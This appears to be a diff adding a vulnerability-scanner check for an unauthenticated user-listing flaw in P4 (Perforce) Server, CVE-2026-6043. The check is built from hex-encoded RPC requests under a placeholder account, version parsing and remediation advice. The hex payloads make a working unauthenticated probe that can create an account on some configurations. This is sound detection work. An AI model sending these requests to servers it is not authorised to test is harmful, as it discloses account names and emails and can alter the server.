@@ -1,0 +1,102 @@
+# CVE-2026-6043 - active proof: P4 Server lists its accounts to a client that never logged in.
+#
+# Read-only on a default server, but tagged `destructive`: with run.users.authorize=1 and dm.user.noautocreate=0 and
+# no password policy, P4 Server creates the unknown account "noctis" while answering (observed on p4d 2025.2).
+# The account list is never copied into the finding. NVD publishes a CVSS v4.0 score only, so no cvss is set.
+uid: 75cc2ddd-95e8-40d4-9b76-95da4636bf2a
+name: "P4 Server lists user accounts without authentication"
+description: |
+  P4 Server releases before 2026.1 answer the users command of a client that never logged in, which discloses account names and email addresses. The feed reads the server release, then asks for one user as an unknown account and reports a reply that contains a user record. A server configured to create unknown accounts while requiring authentication creates the account noctis during this request, so the test runs only when destructive tests are allowed.
+category: auth-bypass
+cves: [CVE-2026-6043]
+severity: high
+confidence_base: 0.30
+tags: [perforce, p4d, helix-core, information-disclosure, intrusive, destructive]
+services: [perforce, p4d]
+ports: [1666]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2026-6043"
+  - "https://help.perforce.com/helix-core/server-apps/p4sag/current/Content/P4SAG/secure-by-default-overview.html"
+
+steps:
+  # One `p4 info` request (Perforce RPC): read-only, no login.
+  - id: info-open
+    action: tcp_open
+    port: "{{port}}"
+    handle: p4
+    timeout_secs: 5
+
+  - id: info-send
+    action: tcp_send
+    handle: p4
+    send_hex: "2e2e000000636c69656e740002000000393900617069000500000039393939390066756e63000800000070726f746f636f6c004b4b000000636c69656e7400060000006e6f637469730063776400010000002f006f730004000000554e4958007573657200060000006e6f637469730066756e630009000000757365722d696e666f00"
+    timeout_secs: 8
+    store_as: info
+
+  - id: info-close
+    action: tcp_close
+    handle: p4
+
+  # Server release from "P4D/<platform>/<year>.<release>/<change>", and the security level the server announces
+  # (no "security" field means level 0; 7365637572697479000100000033 / ..34 are levels 3 and 4).
+  - id: parse
+    action: script
+    store_as: p4
+    code: |
+      let v = "";
+      let old = false;
+      let hardened = false;
+      if type_of(info.response) == "string" && type_of(info.response_hex) == "string" {
+          let m = eregmatch("P4D/[A-Z0-9_]+/(20[0-9][0-9]\\.[0-9]+)/[0-9]+", info.response);
+          if m.len() > 1 {
+              v = m[1];
+              old = int(substr(v, 0, 3)) < 2026;
+          }
+          hardened = stridx(info.response_hex, "7365637572697479000100000033") >= 0
+              || stridx(info.response_hex, "7365637572697479000100000034") >= 0;
+      }
+      #{ version: v, affected: old && !hardened, old: old }
+
+  # `p4 users -m 1` as the account "noctis", only against a release before 2026.1.
+  - id: users-open
+    action: tcp_open
+    port: "{{port}}"
+    handle: p4u
+    condition: "p4.old"
+    timeout_secs: 5
+
+  - id: users-send
+    action: tcp_send
+    handle: p4u
+    condition: "p4.old"
+    send_hex: "2e2e000000636c69656e740002000000393900617069000500000039393939390066756e63000800000070726f746f636f6c005b5b00000000020000002d6d0000010000003100636c69656e7400060000006e6f637469730063776400010000002f006f730004000000554e4958007573657200060000006e6f637469730066756e63000a000000757365722d757365727300"
+    timeout_secs: 8
+    store_as: users
+
+  - id: users-close
+    action: tcp_close
+    handle: p4u
+    condition: "p4.old"
+
+  # A user record carries the "%accessDate%" message format; an authentication challenge does not.
+  - id: verdict
+    action: script
+    store_as: listing
+    condition: "p4.old"
+    code: |
+      type_of(users.response) == "string" && stridx(users.response, "%accessDate%") >= 0
+
+  - id: report
+    action: match
+    condition: "p4.old"
+    source: listing
+    pattern: "^true$"
+    on_match:
+      finding:
+        confidence_delta: 0.65
+        qod: 97
+        title: "P4 Server user accounts listed without authentication"
+        evidence: "p4 users answered with a user record to a client that never logged in (server release {{p4.version}})"
+        remediation: "Upgrade to P4 Server 2026.1 or later, or set run.users.authorize=1, dm.user.noautocreate=2 and security=4, and do not expose the server to untrusted networks."
